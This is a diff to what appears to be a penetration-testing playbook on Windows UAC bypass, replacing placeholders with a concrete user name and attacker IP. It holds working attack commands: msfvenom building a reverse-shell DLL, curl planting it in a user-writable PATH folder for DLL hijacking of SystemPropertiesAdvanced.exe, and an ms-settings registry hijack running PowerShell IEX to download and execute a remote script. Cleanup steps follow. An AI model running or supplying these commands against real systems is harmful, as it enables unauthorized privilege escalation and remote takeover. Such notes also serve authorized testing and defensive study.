@@ -52,7 +52,7 @@ whoami /groups | findstr "Mandatory Label"
 
 # Check user-writable PATH directories
 cmd /c echo %PATH%
-# Look for: C:\Users\<User>\AppData\Local\Microsoft\WindowsApps\
+# Look for: C:\Users\forend\AppData\Local\Microsoft\WindowsApps\
 ```
 
 > [!CHECK]  
@@ -106,13 +106,13 @@ cmd /c echo %PATH%
 Verify the target binary exists and the `WindowsApps` folder is writable.
 ```cmd
 dir C:\Windows\SysWOW64\SystemPropertiesAdvanced.exe
-dir C:\Users\<User>\AppData\Local\Microsoft\WindowsApps\
+dir C:\Users\forend\AppData\Local\Microsoft\WindowsApps\
 ```
 
 ### EXPLOIT
 ```bash
 # 1. Generate malicious DLL on attack machine
-msfvenom -p windows/x64/shell_reverse_tcp LHOST=<ATTACKER_IP> LPORT=4444 -f dll > srrstr.dll
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=172.16.5.200 LPORT=4444 -f dll > srrstr.dll
 
 # 2. Host via HTTP
 python3 -m http.server 8080
@@ -120,7 +120,7 @@ python3 -m http.server 8080
 
 ```powershell
 # 3. Download to user-writable PATH location on target
-curl http://<ATTACKER_IP>:8080/srrstr.dll -o "C:\Users\<User>\AppData\Local\Microsoft\WindowsApps\srrstr.dll"
+curl http://172.16.5.200:8080/srrstr.dll -o "C:\Users\forend\AppData\Local\Microsoft\WindowsApps\srrstr.dll"
 
 # 4. Execute the auto-elevating binary
 C:\Windows\SysWOW64\SystemPropertiesAdvanced.exe
@@ -139,7 +139,7 @@ Catch the reverse shell on your attack machine.
 ### EXPLOIT
 ```cmd
 # 1. Create the registry key structure
-REG ADD HKCU\Software\Classes\ms-settings\Shell\Open\command /d "cmd.exe /c powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://<ATTACKER_IP>/rev.ps1')\"" /f
+REG ADD HKCU\Software\Classes\ms-settings\Shell\Open\command /d "cmd.exe /c powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://172.16.5.200/rev.ps1')\"" /f
 
 # 2. Add the DelegateExecute value (required for the bypass to work)
 REG ADD HKCU\Software\Classes\ms-settings\Shell\Open\command /v DelegateExecute /t REG_SZ /f
@@ -198,7 +198,7 @@ whoami /priv
 ### Action
 ```cmd
 # Remove malicious DLL
-del "C:\Users\<User>\AppData\Local\Microsoft\WindowsApps\srrstr.dll"
+del "C:\Users\forend\AppData\Local\Microsoft\WindowsApps\srrstr.dll"
 
 # Remove registry keys (if using fodhelper/computerdefaults)
 REG DELETE HKCU\Software\Classes\ms-settings\Shell\Open\command /f
